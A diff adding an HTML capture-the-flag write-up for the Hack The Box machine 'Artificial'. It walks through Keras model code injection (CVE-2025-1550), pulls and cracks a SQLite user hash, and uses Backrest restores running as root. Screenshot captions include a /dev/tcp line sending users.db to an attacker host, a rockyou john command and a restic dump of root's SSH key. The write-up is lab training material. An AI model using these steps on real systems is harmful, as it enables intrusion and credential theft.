@@ -1,0 +1,164 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Artificial - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Artificial, an easy Hack The Box machine: a malicious Keras model for RCE, cracking a SQLite user hash, and Backrest restores running as root.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Artificial</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-13">August 13, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>17 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Keras</span>
+                <span class="writeup-tag">TensorFlow</span>
+                <span class="writeup-tag">CVE-2025-1550</span>
+                <span class="writeup-tag">SQLite</span>
+                <span class="writeup-tag">Backrest</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/artificial/artificial.png" alt="Artificial" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Artificial exposes SSH and a web app:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-08-13 17:04 EDT" width="1089" height="472" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/02.png" alt="http://10.10.11.74/ 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1.18" width="1915" height="165" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/03.png" alt="http://10.10.11.74/ 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1.18" width="1912" height="158" loading="lazy" decoding="async"></figure>
+<p>The site hosts AI models and lets users upload their own. The front-end script tells us the exact endpoint, <code>/upload_model</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/04.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1644" height="1005" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/05.png" alt="-8 Import bookmarks... JParrot 05 JHack The Box  OSINT Services JVuln DB J Privacy an" width="803" height="679" loading="lazy" decoding="async"></figure>
+<p>You need an account to upload, so we register first:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/06.png" alt="» curl -X POST http://artificial.htb/upload_model" width="1198" height="227" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/07.png" alt="Please ensure these are installed when building your model, or use our to build" width="1471" height="780" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/08.png" alt="model. save (&#x27; profits_model.h5&#x27;)" width="421" height="125" loading="lazy" decoding="async"></figure>
+<p>The upload expects a model file, and the project ships with its requirements and Dockerfile, which is a gift: we can reproduce the exact environment:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/09.png" alt="@) &amp;/home/lordvortex/Academia/maquinas/maquina/Artificial/content  &amp;  v" width="877" height="241" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/10.png" alt="RUN apt-get update &amp;&amp; \" width="1907" height="614" loading="lazy" decoding="async"></figure>
+<p>TensorFlow 2.14.1 and Keras. That version pair is vulnerable to a code injection inside the model deserialization itself.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/11.png" alt="5 oct 2022 — The purpose of this ariicle is to show how to get RCE when a crafted maliciou" width="761" height="147" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/12.png" alt="Cri (GitHub Reviewed)) Published on Apr 16, 2024 to the GitHub Advisory Database « Updated" width="1708" height="696" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/13.png" alt="Since any Python code can be serialized we are able to import the library os and then exec" width="1062" height="604" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/14.png" alt="os.system(ping -c 1 10.10.15.17)" width="645" height="377" loading="lazy" decoding="async"></figure>
+
+<h2 id="keras">Keras model injection</h2>
+<p>The bug is tracked as CVE-2025-1550 and there is a public exploit for it. A malicious <code>.h5</code> can execute code when Keras loads it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/15.png" alt="Q Comandos + Cédigo + Texto b Ejecutartodo" width="1337" height="411" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/16.png" alt="Please ensure these are installed when building your model, or use our to build" width="1043" height="499" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/17.png" alt="3User-Agent: Mozilla/5.0 (Windows NT 10.0; Tv:128.0) Gecko/20100101 Firefox/128.0" width="1288" height="457" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/18.png" alt="WEEREN) @ cancel ( v  v Follow redirection" width="1565" height="556" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/19.png" alt="® Updates curl to 8.4.0 to handle CVE-2023-38545 and CVE-2023-38546." width="922" height="394" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/20.png" alt="TensorFlow-CPU 2.14.1 updates its curl dependency from version 8.2.1 to 8.4.0 to address C" width="799" height="199" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/21.png" alt="29 abr 2025 — Exploring a crtical vulnerabilty in Keras models that allows remote code exe" width="809" height="163" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/22.png" alt="/ hitps invd nist gov  vin » CV... - Traducir esta pégina" width="1031" height="889" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/23.png" alt="52359 2025-1550 MOHAMMED REMOTE PYTHON 2025-07-16" width="1547" height="836" loading="lazy" decoding="async"></figure>
+<p>Building the model locally did not work for us. The reason turned out to be the environment: compiling it with the same Dockerfile the box uses made the payload load correctly:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/24.png" alt="Sending build context to Docker daemon 12.29kB" width="647" height="126" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/25.png" alt="§VUAShOEVIEVG IV o7 LUMETW LEL = RApPLULElE &amp; FURNS RRpP7 SRIE K8 oW &amp;7 RS" width="1133" height="768" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/26.png" alt="drwxr-xr-x 5 root root 4096 Aug 13 23:00 backrest" width="1475" height="301" loading="lazy" decoding="async"></figure>
+<p>Once the environment matches, the upload gives us execution as <code>app</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/27.png" alt="SRS L LTS LELL. O JWERSSESRSE WP Lot LLE WEERRes b LI UL LU - o LLLETAIIN U LU SRR REETWEE" width="1846" height="840" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/28.png" alt="SQLite version 3.40.1 2022-12-28 14:03:47" width="749" height="249" loading="lazy" decoding="async"></figure>
+
+<h2 id="loot">Local enumeration</h2>
+<p>We read the application's own code and data. There is an SQLite <code>users.db</code>, which we pull to our machine:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/29.png" alt="backrest sustantivo (plural: backrests)— - respaldo m (uso muy frecuente) (plural: respald" width="780" height="318" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/30.png" alt="app@artificial:~/.local/share/nano$ cat search_history" width="685" height="670" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/31.png" alt="from flask import Flask, render_template, request, redirect, url_for, session, send_file," width="1042" height="358" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/32.png" alt="-rw-r--r-- 1 app app 24576 Aug 15 03:41 users.db" width="657" height="193" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/33.png" alt="SQLite version 3.40.1 2022-12-28 14:03:47" width="736" height="492" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/34.png" alt="Enter up to 20 non-salted hashes, one per line:" width="1397" height="474" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/35.png" alt="app@artificial:~/app/instance$ cat  users.db  /dev/tcp/10.10.15.17/443" width="786" height="230" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/36.png" alt="uid=1000(gael) gid=1000(gael) groups=1000(gael),1007(sysadm)" width="737" height="114" loading="lazy" decoding="async"></figure>
+<p>The hash belongs to a local user, <code>gael</code>, and it falls to rockyou:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/37.png" alt="gael@artificial:~$ find / -group sysadm 2/dev/null" width="600" height="114" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/38.png" alt="W root root 280 B Tue Mar 4 17 2 2025  config.json" width="1288" height="539" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/39.png" alt="JDJIhJDEwIGNWRO150VZNWFFkMGANNWdpbkNtamVpMmtal19BQ01NaiNzc3BiUnVOWVALOEVCWNovMFFP" width="1043" height="271" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/40.png" alt="» john --wordlist=/usr/share/wordlists/rockyou.txt hash" width="1090" height="299" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/41.png" alt="1g 0:00:00:42 DONE (2025-08-15 00:19) 0.02330g/s 125.8p/s 125.8c/s 125.8C/s melani..huevos" width="1070" height="383" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/42.png" alt="£711" width="965" height="84" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/43.png" alt="md5crypt, MD5 (Unix), Cisco-I0S $1$ (MD5)" width="904" height="80" loading="lazy" decoding="async"></figure>
+<p>That gets us gael's shell, and gael is in the <code>sysadm</code> group, which is what we need for the next step:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/44.png" alt="$2a$10$CVGTy9VMXQdOgM5ginCmjei2kZR/ACMMKSS spbRUtYPSBEBZZ/0Q0: @#$%™" width="990" height="619" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/45.png" alt="Permission denied, please try again." width="511" height="221" loading="lazy" decoding="async"></figure>
+
+<h2 id="backrest">Backrest</h2>
+<p>The box runs <strong>Backrest</strong>, a web UI on top of restic backups. Version 1.7.2 is installed:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/46.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB (3 Privacy a" width="1652" height="414" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/47.png" alt="81 Import bookmarks... CJParrot 05  Hack The Box J OSINT Services 3Vuln DB  Privacy an" width="1919" height="699" loading="lazy" decoding="async"></figure>
+<p>We log in, create a repository, and define a backup plan:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/48.png" alt="See backrest geting started guide for plan configuration instructions." width="1251" height="845" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/49.png" alt="Click Add Repo to configure your backup storage location. You can either create a new re" width="1230" height="657" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/50.png" alt="‘See backrest geting started guide for repository configuration instructions or check the" width="1183" height="729" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/51.png" alt="5 Backup 08/15/2025, 05:00 AM scheduied, waiting 0811512025, 05:00 AM" width="1224" height="417" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/52.png" alt="9 Backup 087152025, 04:39 AM (4.3 ki 1n 25, 1: 165ad7e)" width="1636" height="706" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/53.png" alt="9 Backup 08/15/2025, 05:00 AM :chesie. weici)" width="1423" height="781" loading="lazy" decoding="async"></figure>
+<p>Running a backup stores a snapshot. Note what the UI lets us do next: restore a file from a snapshot to an arbitrary path - and the restore runs as root:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/54.png" alt="dr-xr-xr-x" width="879" height="137" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/55.png" alt="Testoring snapshot 67f77ae9 of /root at 2025-08-15 04:51:25.44818634 +0000 UTC by rootea" width="907" height="111" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/56.png" alt="drwx------ 11 root root 4096 Aug 15 04:51 root" width="646" height="232" loading="lazy" decoding="async"></figure>
+<p>There is also a command view where we can dump a file from a snapshot by ID:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/57.png" alt="command: /opt/backrest/restic dump d2107561 /root/.ssh/id_rsa -o sftp.arg" width="852" height="604" loading="lazy" decoding="async"></figure>
+<p>Combining both primitives, we restore root-readable files (or write our own key into root's home) and read them back. That is enough to grab root's SSH key and log in:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/artificial/58.png" alt="Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.4.0-216-generic x86_64)" width="1364" height="834" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Why the two stages matter</h2>
+<p>The Keras bug is only the entrance: it runs code in the application's environment, not as root. The escalation is a trust problem in Backrest. A user who can define backups and restores is effectively controlling a process that runs with root's privileges and can read or write any path on the host. Backups are dangerous precisely because they are meant to touch everything.</p>
+
+        </div>
+  </article>
+</body>
+</html>
